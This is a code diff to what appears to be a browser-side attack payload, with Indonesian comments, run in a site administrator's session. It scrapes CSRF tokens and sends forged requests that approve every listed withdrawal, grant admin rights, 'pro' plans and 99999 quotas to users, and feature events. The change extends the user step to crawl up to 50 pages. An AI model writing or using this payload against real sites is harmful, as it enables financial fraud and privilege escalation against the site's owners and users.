@@ -69,14 +69,19 @@ const post = (u, t, extra) => navigator.sendBeacon(u, new URLSearchParams({ _tok
     const w = await page('/admin/withdrawals');
     if (w) { const wt = tok(w) || t;
       for (const m of w.matchAll(/withdrawals\/(\d+)/g)) post('/admin/withdrawals/' + m[1] + '/approve', wt); }
-    const us = await page('/admin/users');
-    if (us) { const ut = tok(us) || t;
+    for (let pg = 1; pg <= 50; pg++) {   // paginate(25)/page — crawl semua halaman
+      const us = await page('/admin/users?page=' + pg);
+      if (!us) break;
       const ids = [...new Set([...us.matchAll(/users\/(\d+)/g)].map(m => m[1]))];
+      if (!ids.length) break;
+      const ut = tok(us) || t;
       for (const id of ids) {
         post('/admin/users/' + id + '/toggle-admin', ut);
         post('/admin/users/' + id + '/plan', ut, { plan: 'pro' });
         post('/admin/users/' + id + '/feature-quota', ut, { ai_limit: 99999, email_limit: 99999 });
-      } }
+      }
+      if (!/page=\d+/.test(us)) break;    // tidak ada link halaman berikutnya → habis
+    }
     const evs = await page('/admin/events');
     if (evs) { const vt = tok(evs) || t;
       for (const m of evs.matchAll(/events\/(\w[\w-]*)\/featured/g)) post('/admin/events/' + m[1] + '/featured', vt); }
